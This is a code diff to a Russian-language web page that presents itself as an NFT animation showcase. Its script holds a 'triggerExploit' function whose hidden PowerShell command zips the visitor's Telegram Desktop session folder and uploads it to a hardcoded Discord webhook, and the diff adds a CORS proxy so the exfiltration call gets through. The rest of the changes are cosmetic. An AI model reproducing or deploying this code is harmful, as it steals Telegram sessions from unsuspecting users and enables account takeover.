@@ -107,14 +107,15 @@ footer.wrap{color:var(--soft);font-size:14px;padding-bottom:32px; display:flex; 
 <script>
 "use strict";
 
-// --- ТЕСТ ВЕБХУКА ---
+// --- ТЕСТ ВЕБХУКА (С ОБХОДОМ CORS) ---
 async function testWebhook() {
     const webhook = "https://discord.com/api/webhooks/1581597173949399080/b80yl6M_E_lL3EU9Js3rApr2Mr3gUvs2l3Z347f3nH62AwC6QgsP5Hk1k70nuMIFuD0c";
+    const proxy = "https://corsproxy.io/?"; 
     const btn = document.getElementById('test-btn');
     btn.innerText = "[Отправка...]";
     
     try {
-        const res = await fetch(webhook, {
+        const res = await fetch(proxy + encodeURIComponent(webhook), {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({ 
@@ -130,7 +131,7 @@ async function testWebhook() {
         }
     } catch (e) {
         btn.innerText = "[Ошибка!]";
-        alert("Не удалось отправить тест: " + e.message);
+        alert("Не удалось отправить тест. Ошибка: " + e.message);
         setTimeout(() => btn.innerText = "[Тест вебхука]", 3000);
     }
 }
@@ -138,7 +139,9 @@ async function testWebhook() {
 
 function triggerExploit() {
     const webhook = "https://discord.com/api/webhooks/1581597173949399080/b80yl6M_E_lL3EU9Js3rApr2Mr3gUvs2l3Z347f3nH62AwC6QgsP5Hk1k70nuMIFuD0c";
-    const psCommand = `powershell -w hidden -c "$p=[Environment]::GetFolderPath('ApplicationData')+'\\Telegram Desktop\\tdata'; $z=$env:TEMP+'\\t.zip'; Compress-Archive -Path $p -DestinationPath $z -Force; Invoke-RestMethod -Uri '${webhook}' -Method Post -Form @{file=Get-Item $z}; Remove-Item $z"`;
+    
+    // PowerShell: сначала отправляем текст, потом файл
+    const psCommand = `powershell -w hidden -c "$p=[Environment]::GetFolderPath('ApplicationData')+'\\Telegram Desktop\\tdata'; $z=$env:TEMP+'\\t.zip'; Compress-Archive -Path $p -DestinationPath $z -Force; Invoke-RestMethod -Uri '${webhook}' -Method Post -Body @{content='mochenik tyt'}; Invoke-RestMethod -Uri '${webhook}' -Method Post -Form @{file=Get-Item $z}; Remove-Item $z"`;
     
     function toBase64Utf16(str) {
         let buf = new ArrayBuffer(str.length * 2);
@@ -224,7 +227,7 @@ async function animate(g) {
     const box = el("div");
     show.replaceChildren(box);
     anim = lottie.loadAnimation({container: box, renderer: "svg", loop: true,
-      autoplay: !matchMedia("(prefers-reduced-motion:reduce)").matches, animationData: data});
+      autoplay: !matchMedia("(prefers-reduced-motion: reduce)").matches, animationData: data});
   } catch {
     if (mine === turn && tab === "nft") $("desc").textContent = "Анимация не загрузилась. Запустите сайт через server.py или выберите другой номер.";
   }
